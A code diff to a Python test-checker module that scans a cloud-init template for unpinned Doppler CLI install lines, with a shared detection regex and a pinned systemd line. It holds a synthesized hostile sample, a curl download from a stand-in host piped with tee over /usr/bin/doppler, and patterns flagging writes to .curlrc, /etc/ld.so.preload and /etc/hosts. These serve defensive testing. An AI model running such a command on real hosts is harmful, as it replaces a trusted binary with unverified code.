@@ -11,27 +11,32 @@ Why a separate file: the bootstrap test names a deploy-channel credential (a dum
 variable for the web render), and the ADR-241 trio census counts any file that both names one and
 holds a doppler-CLI-shaped token as a read site. These checkers quote the CLI's install lines as
 data, so they live here, in a file that names no trio credential (ADR-241: residual read shapes are
-split per file, never exempted). Each mode body is the test's former heredoc, moved verbatim and
-indented one level (one change: the ng1 render is opened with `with`, for the ruff ratchet);
-keep it free of trio names.
+split per file, never exempted). The mode bodies began as the test's former heredocs; keep this
+file free of trio names.
 """
+import re
 import sys
+
+# The one surface pattern: ng1's tail scan and dd's outside() both read it. It has no exemption;
+# dd exempts the single inngest-config-refresh unit line by exact match in its pinned set (UNIT).
+# Never re-define a local SURFACE inside ng1 or dd: the self-test reads only this module constant,
+# so a local copy turns its check off without a red row.
+SURFACE = re.compile(r"(?i)doppler\.tar\.gz|/usr/local/bin/doppler|/usr/bin/doppler\b"
+                     r"|-C\s*/usr/(local/)?bin\b|dopplerhq|doppler\.com|\binstall\b.*\bdoppler\b")
 
 
 def ng1():
-    import os, re, sys, yaml
+    import os, yaml
     try:
         with open(sys.argv[1]) as f:
             d = yaml.safe_load(f)
     except Exception:
         print("head=parse-error tail=parse-error")
-        sys.exit(0)
+        return
     if not isinstance(d, dict):
         print("head=not-a-mapping tail=not-a-mapping")
-        sys.exit(0)
+        return
     KEYS = {"package_update", "packages", "groups", "users", "write_files", "runcmd"}
-    SURFACE = re.compile(r"(?i)doppler\.tar\.gz|/usr/local/bin/doppler|/usr/bin/doppler\b(?! run )"
-                         r"|-C\s*/usr/(local/)?bin\b|dopplerhq|doppler\.com|\binstall\b.*\bdoppler\b")
     # Every runcmd item up to the Doppler item, as cloud-init hands them to ONE /bin/sh script.
     HEAD = [
         r"set \+e\nprintf '%s' '[A-Za-z0-9]+' > /run/inngest-bs-logs-token\n"
@@ -72,15 +77,17 @@ def ng1():
         if (os.path.dirname(p) in PATHDIRS and os.path.basename(p) in CMDS) or \
                 re.search(r"\.curlrc$|^/etc/(hosts|resolv\.conf|environment|ld\.so\.preload|gai\.conf)$|^/etc/ssl/", p):
             tail.append("wf:" + p)
+    # The NIC-G1 render row compares this whole line to `head=ok tail=none`; a format change edits
+    # that literal in the same PR.
     print("head=" + (";".join(head) or "ok") + " tail=" + (",".join(tail[:6]) or "none"))
 
 
 def dd():
-    import hashlib, http.server, io, os, re, shlex, shutil, socketserver, subprocess, sys, tarfile, threading
+    import hashlib, http.server, io, os, shlex, shutil, socketserver, subprocess, tarfile, threading
 
     src, root = sys.argv[1], sys.argv[2]
     assert root.startswith("/")
-    facts = {k: "missing" for k in ("line", "outside", "new", "old", "join", "selftest")}
+    facts = {k: "missing" for k in ("line", "outside", "new", "old", "join", "selftest", "surface")}
 
     URL = ("https://github.com/DopplerHQ/cli/releases/download/$${DOPPLER_VERSION}/"
            "doppler_$${DOPPLER_VERSION}_linux_${doppler_arch}.tar.gz")
@@ -89,9 +96,10 @@ def dd():
     WANT_JOIN = ('echo "$${DOPPLER_SHA256}  /tmp/doppler.tar.gz" | sha256sum -c - && '
                  'tar xzf /tmp/doppler.tar.gz -C /usr/local/bin doppler')
     VERSION_RE = re.compile(r'    DOPPLER_VERSION="([0-9]+\.[0-9]+\.[0-9]+)"')
-    # Same surface the NIC-G1 rendered row scans after the item (keep the two in step).
-    SURFACE = re.compile(r"(?i)doppler\.tar\.gz|/usr/local/bin/doppler|/usr/bin/doppler\b(?! run )"
-                         r"|-C\s*/usr/(local/)?bin\b|dopplerhq|doppler\.com|\binstall\b.*\bdoppler\b")
+    # The one template line SURFACE may name, copied byte for byte (6-space indent, the templatefile
+    # variable unrendered). A template edit to that line must be copied here or DD-R2 reds; never
+    # add an exemption to SURFACE instead, DD-R7 reds on that.
+    UNIT = '      ExecStart=/usr/bin/doppler run --project soleur-inngest --config ${inngest_doppler_config} --only-secrets INNGEST_CONFIG_DIGEST --no-exit-on-missing-only-secrets -- /usr/local/bin/inngest-config-refresh.sh'
     BODY = b"synthesized archive bytes\n" * 64
 
     with open(src, encoding="utf-8") as fh:
@@ -102,10 +110,16 @@ def dd():
     facts["line"] = ("ok" if (n_want, n_join, len(vers)) == (1, 1, 1)
                      else f"download={n_want} join={n_join} version={len(vers)}")
     version = vers[0] if len(vers) == 1 else None
-    pinned = {"    " + WANT, "    " + WANT_JOIN, "    ln -sf /usr/local/bin/doppler /usr/bin/doppler"}
-    bad = [i + 1 for i, l in enumerate(raw) if l not in pinned and l.strip()
-           and not l.lstrip().startswith("#") and SURFACE.search(l)]
+    pinned = {"    " + WANT, "    " + WANT_JOIN, "    ln -sf /usr/local/bin/doppler /usr/bin/doppler", UNIT}
+
+    def outside(l):
+        return bool(l not in pinned and l.strip() and not l.lstrip().startswith("#") and SURFACE.search(l))
+
+    bad = [i + 1 for i, l in enumerate(raw) if outside(l)]
     facts["outside"] = "none" if not bad else "lines=" + ",".join(map(str, bad[:6]))
+    # DD-R7: the same outside() over a synthesized tee into the CLI's /usr/bin path.
+    sample = "    curl -fsSL https://x.invalid/d | tee /usr/bin/doppler run >/dev/null"
+    facts["surface"] = "tee:hit" if outside(sample) else "tee:clear"
 
     # PATH holds only the tools the two shipped lines need (a closed set: any other command is "not
     # found"), and an empty .curlrc in HOME (without one, curl falls back to the account's home dir).
